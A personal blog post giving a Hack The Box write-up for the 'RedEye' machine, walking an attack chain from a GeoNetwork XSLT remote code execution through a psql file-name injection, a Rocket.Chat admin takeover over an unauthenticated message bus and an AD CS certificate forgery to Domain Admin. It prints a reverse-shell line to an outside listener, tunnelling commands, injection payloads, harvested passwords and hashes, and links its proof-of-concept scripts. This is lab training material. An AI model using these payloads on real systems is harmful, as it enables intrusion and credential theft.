@@ -1,0 +1,431 @@
+
+HTB Writeup - RedEye » ghcp.in
+☾ Dark theme
+☼ Light theme
+RU
+▶ Now playing: Limp Bizkit — Break Stuff [2:47]    ***   
+Home
+  |  
+Tags
+  |  
+About
+  |  
+Contact
+  |  
+RSS
+ghcp
+in
+In Hack We Trust
+Posts on site: 
+5
+ Tags on site: 
+13
+ Updated: 
+02.12.2026
+Home
+Articles
+Tags
+About
+Welcome to ghcpin!   *** New: QR phishing breakdown ***  ***
+New on site
+HTB Writeup - RedEye
+20.11.2026
+SE. Fundamental
+22.10.2026
+QR phishing: how "quishing" works and how not to fall for it
+20.10.2026
+Nmap cheat sheet for beginners
+12.10.2026
+Storing passwords in 2026: bcrypt, scrypt or Argon2
+28.09.2026
+Navigation
+Home page
+Articles
+(5)
+All tags
+About
+Tag cloud
+AD
+cheat sheet
+cryptography
+development
+HTB
+machine
+network
+nmap
+passwords
+phishing
+social
+social engineering
+writeup
+Links
+BDU
+OWASP
+Exploit-DB
+MITRE ATT&CK
+NVD (CVE)
+HackTricks
+ghcp.in
+ » 
+Articles
+ » HTB Writeup - RedEye
+HTB Writeup - RedEye
+POST
+  Author: 
+ghcpin
+  |  20.11.2026  |  1210 words, ~6 min
+I barely managed to pull it off. The dry report will contain some magic of various kinds (you’ll see it by the end). I won’t explain, you’ll read the regular reports once the box comes out of the release week. And until then, suffer.
+HTB Team plz dont ban
+A multi-machine box for an airline where everyone flies: planes, tickets, and privileges. The chain: GeoNetwork RCE → gisops → domain → Rocket.Chat admin → password from the inbox → local admin → ADCS → Domain Admin.
+Network Diagram
+The platform IP is the “showcase”. Behind it hides a whole domain:
+Host
+IP
+Role
+edge
+10.129.x.x
+DNAT inside
+GN01
+192.168.100.2
+Ubuntu: GeoNetwork 4.4.11, Rocket.Chat 8.8.0
+DC01
+192.168.100.1
+Win Server 2022: DC, ADCS, ADFS
+WKSTN01
+192.168.100.3
+domain workstation
+All names (
+geo.
+, 
+chat.
+, 
+sts.airways.htb
+) lead to the same edge IP, the backend is chosen by vhost. Outwardly only 80 (geo), 443 (sts/ADFS), 3000 (chat) and 22 (GN01) are exposed. Not 445, not 636, not 135 - first get to GN01 .
+1. Recon
+nmap -Pn -sT -p- --min-rate 500 -T4 --open 10.129.x.x
+80/tcp open http geo.airways.htb -> GeoNetwork 4.4.11
+443/tcp open https sts.airways.htb -> ADFS на DC01
+3000/tcp open http chat.airways.htb -> Rocket.Chat 8.8.0
+22/tcp open ssh -> GN01
+In fact, I ran rustscan (nmap is the same, just tedious) - screenshot from it, the output is identical:
+2. GN01: GeoNetwork RCE (geonetwork)
+GeoNetwork greets us with an anonymous XSLT formatter upload and a Saxon with Java extensions enabled. What could go wrong? Everything will go wrong.
+python3 gn_run.py --base http://geo.airways.htb \
+ --uuid b8c9d0e1-cdef-0123-4567-888888888888 \
+ --name gnv --cmd 'id; hostname'
+uid=999(geonetwork) gid=989(geonetwork) groups=989(geonetwork)
+GN01
+The vulnerability: 
+POST /geonetwork/srv/api/formatters
+ without a session, the XSLT triggers 
+java.lang.Runtime.exec
+. The record UUID is not validated - a template with 
+match="/"
+ will run against anything, so even a dummy UUID will do. The script 
+scripts/gn_run.py
+ is a working PoC, +/-15 seconds per command. Straight from the shell, we bring up the infrastructure:
+# reverse shell на наш listener
+nohup bash -i >& /dev/tcp/<our_vpn_ip>/9001 0>&1 &
+# SOCKS внутрь сети
+/tmp/chisel client <our_vpn_ip>:8001 R:socks R:1636:192.168.100.1:636
+The shell catches penelope - the agent puts itself on the target, raises the PTY, beautiful:
+Next, everything goes through proxychains (SOCKS 127.0.0.1:1080) and the forward 
+127.0.0.1:1636
+ -> 
+DC01:636
+ for LDAPS.
+Time zone
+. The host clock lags the box by 7 hours, and Kerberos fails with 
+KRB_AP_ERR_SKEW
+. The fix came from snyh_ja - libfaketime:
+gcc -shared -fPIC -o /tmp/faketime.so /tmp/faketime.c -ldl
+FTOFF=25200 # +7 часов, магия ниже
+3. GN01: from geonetwork to gisops (aodb-ingest)
+On GN01 the GIS stack is running: PostGIS + the spool 
+/srv/gis/spool/incoming
+ + the systemd service 
+aodb-ingest
+, which builds one for every 
+.tif/.vrt
+:
+layer=$(basename "${src%.*}")
+raster2pgsql -s 4326 -d -I -C -F -t 256x256 "$src" "gis.${layer}" \
+ | psql -q -d geonetwork_db -U gis_etl
+Three facts that came together in the RCE:
+the file name is inserted into SQL as an identifier 
+without quotes
+;
+psql
+ executes meta-commands - 
+\!
+ runs a shell command 
+in the client
+;
+the 
+psql
+ client is 
+gisops
+, though the DB user is 
+gis_etl
+.
+The file doesn’t have to be a real TIFF - GDAL sniffs the contents, so any valid VRT works inside. The problem was, to be precise, the 
+";
+ in the shell-created file name (history expansion, multi-layer escaping) - so we write the files via Python, 
+scripts/make_vrt.py
+:
+python3 make_vrt.py 's=$(pwd);s=${s%%${s#?}};cat ${s}etc${s}airport-gis${s}notify.env > ${s}srv${s}gis${s}spool${s}incoming${s}ne.txt;chmod 644 ${s}srv${s}gis${s}spool${s}incoming${s}ne.txt'
+# 10 секунд -> cat /srv/gis/spool/incoming/ne.txt
+RC_URL=https://chat.airways.htb
+RC_CHANNEL=ops-aim
+RC_USER=gabby.t
+RC_PASS=behKRZudaZ0!
+The password turned out to be not just a Rocket.Chat password, but a 
+domain
+ password for gabby.t (the LDAPS bind to DC01 works). Classic: password reuse - the same password used twice, and both times it was bad.
+4. Rocket.Chat: from user to admin in one go
+Password login to RC is disabled (SAML-only), but gabby.t is a regular 
+user
+: private channels aren’t read, settings aren’t changed. A dead end? Not quite.
+Moleculer bus is not a boundary
+Rocket.Chat communicates with itself via the Moleculer transport - a TCP port without authorization (we looked for a high port in 
+ss -tlnp
+ on GN01, it was 41925). Frame: 6-byte header (XOR checksum + big-endian length + type), followed by JSON.
+The chain on the receiving side looks like this:
+matrix.broadcast (moleculer-событие)
+ -> StreamerCentral.instances['local'].__emit(eventName, ...args)
+ (stream 'local' - serverOnly)
+ -> notifications.streamLocal.on('broadcast', ({eventName, args}) =>
+ api.broadcastLocal(eventName, ...args))
+ -> LocalBroker.events.emit('watch.settings', record)
+ -> MeteorService: settings.set(record) // прямо в in-memory кэш
+Key insight: 
+a double wrapper is needed
+. We publish the event 
+'broadcast'
+, which emits 
+'broadcast'
+ on the stream 
+'local'
+, which then unfolds into 
+watch.settings
+. A plain 
+watch.settings
+ straight away dies in dead code, never reaching the settings cache.
+scripts/rc_admin.py
+ does everything in one run:
+python3 rc_admin.py 41925 backup.ops 'Str0ng#Passw0rd123'
+[*] три события ушли на шину
+[+] token : OULcVDrnHQkp-6U4w-j1ayTww-...
+[+] userId: 3qJBuBZcmGabrig3y
+[+] roles : ['admin']
+It works. First try. Honestly, truly:
+In essence: registration is open, approvals are disabled, the default role is 
+admin
+. The next registered user is already an admin. The bus audience is the audience that doesn’t listen to you.
+5. isabel.o: the password is in the inbox
+As admin, we dump the whole RC (
+scripts/rc_dump.py
+): channels, private groups, DMs of all users. There’s no password anywhere. But DMs - no: the admin doesn’t see other people’s private messages.
+The trick: 
+users.update
+ allows the admin to change the local password of anyone:
+curl -X POST http://192.168.100.2:5000/api/v1/users.update \
+ -H "X-Auth-Token: $TOKEN" -H "X-User-Id: $UID" \
+ -d '{"userId":"27HCoEj5w44DKfbXX","data":{"password":"Temp#Pass1234"}}'
+Let’s log in as isabel.o and read the only DM - with owen.f:
+isabel.o: Owen, I've managed to lock myself out - too many bad attempts
+ while I was testing the new sign-in. Can you unlock/reset me...
+owen.f: Done. Unlocked your account and reset the password to
+ ChangeTempP4ss123! - log in with that and change it straight away.
+owen.f: It's set to change-at-next-logon so it'll force you anyway...
+Isabel.O : ChangeTempP4ss123!
+We try to log in - and here’s the change-at-next-logon flag:
+STATUS_PASSWORD_MUST_CHANGE
+We change the password via SAMR, having the old one (through DC, faketime mandatory):
+LD_PRELOAD="/tmp/faketime.so .../libproxychains.so.3" FTOFF=25200 \
+ python3 changepasswd.py -protocol rpc-samr \
+ 'AIRWAYS.HTB/Isabel.O:ChangeTempP4ss123!@192.168.100.1' \
+ -newpass 'R3deye#Solv2026'
+# [*] Password was changed successfully.
+We’ll remember faketime later. It will come in handy. 
+kerberos acts up behind my back
+6. WKSTN01: user.txt
+nxc smb 192.168.100.3 -u Isabel.O -p 'R3deye#Solv2026' --shares
+ADMIN$ READ,WRITE
+C$ READ,WRITE
+[+] airways.htb\Isabel.O:R3deye#Solv2026 (Pwn3d!)
+isabel.o is a direct member of 
+BUILTIN\Administrators
+ on WKSTN01. The local admin on the workstation can read 
+C$
+ - let’s take the flag:
+smbclient //192.168.100.3/C$ -U 'AIRWAYS.HTB\Isabel.O%R3deye#Solv2026' \
+ -c 'get Users\Administrator\Desktop\user.txt user.txt'
+cat user.txt
+user.txt is on the local Administrator’s desktop, not isabel’s - a nice hint that real admin access is still far away.
+7. DC01: ADCS - the certificate that grants itself the Administrator role
+On DC01: AD CS with CA 
+AIRWAYS-DC01-CA
+ and the policy module 
+TameMyCerts.Policy
+. The module re-reads 
+C:\PolicyFiles\<TemplateName>.xml
+ on every request and can rewrite SANs and add custom extensions.
+The directory ACL: 
+BUILTIN\Users
+ has 
+(CI)(AD)
+ - 
+create new files
+. Existing ones (
+GroupPolicy_Audit.xml
+) cannot be overwritten - false confidence.
+Obtaining Access to C:\PolicyFiles
+For isabel.o on DC01, C$, WinRM and WMI are closed - but she has 
+RDP
+ (Remote Desktop Users + RDP on DC01 is allowed for domain users). We get to an interactive session via Xvfb + remmina + SOCKS:
+Xvfb :99 -screen 0 1400x900x24 &
+LD_PRELOAD="/tmp/faketime.so" proxychains remmina -c dc01.remmina
+In the session, we read what is actually there:
+Get-ChildItem C:\PolicyFiles | ForEach-Object Name
+GroupPolicy_Audit.xml
+ - there’s only one, and its rules are harmless (just key 256):
+And the 
+User
+ template is available to Domain Users (
+-513
+ has the Enroll right). We try 
+certreq
+ via atexec - template deny. We try 
+certipy req
+ via RPC:
+[*] Request ID is 19
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'Isabel.O@airways.htb'
+granted. Moral: the task scheduler (S4U) token is limited, but RPC with NTLM is full-fledged. We noted it down, and put it to use.
+User.xml - rewriting the certificate before issuance
+We create 
+C:\PolicyFiles\User.xml
+ (straight from the RDP session, base64+WriteAllBytes is easiest to paste via clipboard). TameMyCerts rules:
+wipe the UPN and rfc822Name of the real owner (Value=“” Force=true);
+put in the UPN Administrator@airways.htb;
+add extension 1.3.6.1.4.1.311.25.2 with the domain’s SID-500 DER.
+<CertificateRequestPolicy xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance">
+ <OutboundSubjectAlternativeName>
+ <OutboundSubjectRule>
+ <Field>userPrincipalName</Field><Value></Value>
+ <Mandatory>false</Mandatory><Force>true</Force>
+ </OutboundSubjectRule>
+ <OutboundSubjectRule>
+ <Field>rfc822Name</Field><Value></Value>
+ <Mandatory>false</Mandatory><Force>true</Force>
+ </OutboundSubjectRule>
+ <OutboundSubjectRule>
+ <Field>userPrincipalName</Field><Value>Administrator@airways.htb</Value>
+ <Mandatory>true</Mandatory><Force>true</Force>
+ </OutboundSubjectRule>
+ </OutboundSubjectAlternativeName>
+ <CustomCertificateExtensions>
+ <CustomCertificateExtension>
+ <Oid>1.3.6.1.4.1.311.25.2</Oid>
+ <Value>MD2gOwYKKwYBBAGCNxkCAaAtBCtTLTEtNS0yMS04Mjk4MDg5MzYtMjczOTU4NDMwMi02NzAxNDIxODItNTAw</Value>
+ </CustomCertificateExtension>
+ </CustomCertificateExtensions>
+</CertificateRequestPolicy>
+The same domain SID as in the writeup - the box is deployed from an image with a fixed SID. The base64 value is the DER wrapper 
+{OID 1.3.6.1.4.1.311.25.2.1, SID-string}
+.
+How it looked in the console (a long base64 string is pasted via clipboard, otherwise the PS console gets stuck):
+We request the certificate:
+certipy req -u 'Isabel.O@airways.htb' -p 'R3deye#Solv2026' \
+ -dc-ip 192.168.100.1 -ca 'AIRWAYS-DC01-CA' -template User -out adm
+[*] Request ID is 20
+[*] Successfully requested certificate
+[*] Got certificate with UPN 'Administrator@airways.htb'
+[*] Certificate object SID is 'S-1-5-21-829808936-2739584302-670142182-500'
+The certificate belongs to isabel.o, but 
+claims to be Administrator
+, with the SID extension 
+-500
+. PKINIT trusts the SID, not the name in the CN. The KDC didn’t compare the SID with the requester - that’s the hole.
+Final: PKINIT and root.txt
+certipy auth -pfx adm.pfx -dc-ip 192.168.100.1 -username Administrator
+[*] Got TGT
+[*] Got hash for 'administrator@airways.htb':
+ aad3b435b51404eeaad3b435b51404ee:c15cb8f78e8d2be4b3abefb3808844c2
+Pass the hash and get the flag:
+python3 atexec.py -hashes 'aad3b435b51404eeaad3b435b51404ee:c15cb8f78e8d2be4b3abefb3808844c2' \
+ 'AIRWAYS.HTB/Administrator@192.168.100.1' \
+ 'type C:\Users\Administrator\Desktop\root.txt'
+And he got it:
+PPS: If there’s something unclear, write in the channel. I’ll explain, I’ll tell.
+📎 Attachments (4)
+gn_run.py
+GeoNetwork 4.4.11 (CVE-2026-63219 + CVE-2026-58400)
+PY
+4513 B
+↓
+make_vrt.py
+Injection into aodb-ingest (GN01): VRT file with an “evil” name
+PY
+1463 B
+↓
+rc_admin.py
+Rocket.Chat: from guest on the Moleculer bus to admin in one launch
+PY
+3760 B
+↓
+rc_dump.py
+Export ALL Rocket.Chat chats as an admin
+PY
+2027 B
+↓
+Tags: 
+HTB
+, 
+AD
+, 
+machine
+, 
+writeup
+« SE. Fundamental
+Terminal
+Find me
+Telegram
+channel / DM
+Hack The Box
+my profile
+[matrix]
+chat with me
+𝕏
+follow me
+Put our button on your site: select the code (Ctrl+A) and copy it (Ctrl+C).
+Certificates
+Russian Championship in professional skill development InfoSec -> 1st Place
+Firpo, 2023
+↓
+My findings
+DEAD INTERNET
+theory
+MANIFESTO
+Unabomber, 1995
+I2P
+invisible internet
+PENTEST NOTES
+pentestnotes.ru
+PHRACK
+since 1985
+2600
+hacker quarterly
+VOID
+linux inside
+Tor
+onion routing
+EFF
+defend privacy
+VIM
+:wq
+BEST VIEWED
+with any browser
+RSS
+subscribe
